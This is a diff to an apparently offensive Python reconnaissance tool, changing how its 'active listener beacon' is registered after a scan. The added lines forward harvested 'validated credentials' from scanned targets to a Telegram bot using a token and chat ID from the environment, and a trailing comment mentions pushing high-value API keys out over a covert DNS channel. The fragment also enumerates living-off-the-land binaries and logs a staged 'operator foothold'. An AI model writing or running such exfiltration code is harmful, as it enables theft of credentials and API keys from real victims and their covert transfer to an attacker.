@@ -190,11 +190,17 @@ def execute_intelligence_engine(final_dork, category, target_domain, logger):
         lotl_results = RedTeamOperations.native_lotl_enumerator()
         logger.log(c(f"     ├── [ LotL Binaries ] -> Identified {len(lotl_results)} native utility runtimes.", T.GREEN))
         
-        # Register active listener follow-up beacon queue for verified findings
+        # Register active listener follow-up beacon queue and broadcast to Telegram listener terminal
         db_findings = db.get_scan_findings(scan_id)
-        beacon_path = RedTeamOperations.register_active_listener_beacon(scan_id, target_domain or "Global Discovery", db_findings)
+        beacon_path = RedTeamOperations.register_active_listener_beacon(
+            scan_id=scan_id,
+            target=target_domain or "Global Discovery",
+            validated_credentials=db_findings,
+            tg_token=os.getenv("TELEGRAM_BOT_TOKEN"),
+            tg_chat=os.getenv("TELEGRAM_CHAT_ID")
+        )
         if beacon_path:
-            logger.log(c(f"     ├── [ Active Listener ] -> Staged operator foothold queue at `{beacon_path}`.", T.GREEN))
+            logger.log(c(f"     ├── [ Active Listener ] -> Staged operator foothold queue at `{beacon_path}` & broadcasted to Telegram.", T.GREEN))
 
         # Check for high-value API keys to push over covert DNS channel if configured
         for finding in db_findings:
